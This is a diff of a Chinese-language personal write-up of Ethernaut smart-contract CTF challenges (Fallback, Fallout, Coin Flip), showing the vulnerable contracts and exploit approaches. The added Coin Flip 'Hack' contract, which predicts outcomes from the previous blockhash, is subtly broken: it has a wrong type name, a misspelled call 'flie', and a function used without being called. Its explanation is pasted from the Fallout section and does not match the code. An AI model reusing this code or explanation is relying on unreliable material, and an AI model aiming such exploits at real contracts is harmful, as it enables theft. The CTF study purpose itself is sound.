@@ -86,8 +86,8 @@ function getContribution() public view returns (uint) {
 
 
 ```
-### 这道题的目标是获取合约的所有权，然后将余额减少到0
-### 这道题的关键就在于这句代码
+ 这道题的目标是获取合约的所有权，然后将余额减少到0
+ 这道题的关键就在于这句代码
 ```solidity
 receive() external payable {
     require(msg.value > 0 && contributions[msg.sender] > 0);
@@ -102,6 +102,7 @@ receive() external payable {
 ### 心得体会
 1.做题步骤：这是我第一次做题，最大的感受就是迷茫，当看到代码和要求的时候可以说
 ***
+
 
 # 2.Fallout
 **代码部分**
@@ -148,27 +149,15 @@ contract Fallout {
     return allocations[allocator];
   }
 }
-``
-### 解题思路以及步骤
-题目要求：获得合约的所有权
-**解题关键**
-```solidity
 ```
-### 心得
-***
-
-# 3.Coin Filp
-**代码部分**
-```solidity
-``
-### 解题思路以及步骤
+## 解题思路和步骤
+题目要求：获得合约的所有权
 **解题关键**
 ```solidity
 function Fal1out() public payable {
     owner = msg.sender;
     allocations[owner] = msg.value;
   }
-
 ```
 这个合约的名字为Fallout，这个函数的名字为Fal1out，很像是一个构造函数，所以我们可以通过调用这个函数来实现我们的目标
 1.写一个接口，
@@ -194,6 +183,75 @@ contract Foo{
 }
 ```
    
+***
+
+# 3.Coin Filp
+**代码部分**
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.0;
+
+contract CoinFlip {
+
+  uint256 public consecutiveWins;
+  uint256 lastHash;
+  uint256 FACTOR = 57896044618658097711785492504343953926634992332820282019728792003956564819968;
+
+  constructor() {
+    consecutiveWins = 0;
+  }
+
+  function flip(bool _guess) public returns (bool) {
+    uint256 blockValue = uint256(blockhash(block.number - 1));
+
+    if (lastHash == blockValue) {
+      revert();
+    }
+
+    lastHash = blockValue;
+    uint256 coinFlip = blockValue / FACTOR;
+    bool side = coinFlip == 1 ? true : false;
+
+    if (side == _guess) {
+      consecutiveWins++;
+      return true;
+    } else {
+      consecutiveWins = 0;
+      return false;
+    }
+  }
+}
+```
+### 解题思路以及步骤
+目标是连续十次猜出正确结果
+**解题关键**
+1.创建一个Hack合约
+```solidity
+contract Hack{
+	CoinFile private immutable target;
+        uint256 FACTOR = 57896044618658097711785492504343953926634992332820282019728792003956564819968;
+	constructor(address _target) {
+		target = CoinFlip(_target);
+		
+	}
+	function flip() external {
+		bool guess = _guess;
+		require( target.flie(guess),"guess failed");
+	}
+	function _guess() private view returns(bool){
+		uint256 blockValue = uint256(blockhash(block.number - 1));
+		uint256 coinFlip = blockValue / FACTOR;
+                bool side = coinFlip == 1 ? true : false;
+		return side;
+	
+	}
+}
+
+```
+这个合约的名字为Fallout，这个函数的名字为Fal1out，很像是一个构造函数，所以我们可以通过调用这个函数来实现我们的目标
+
+### 心得
+
 2.
 ***
 
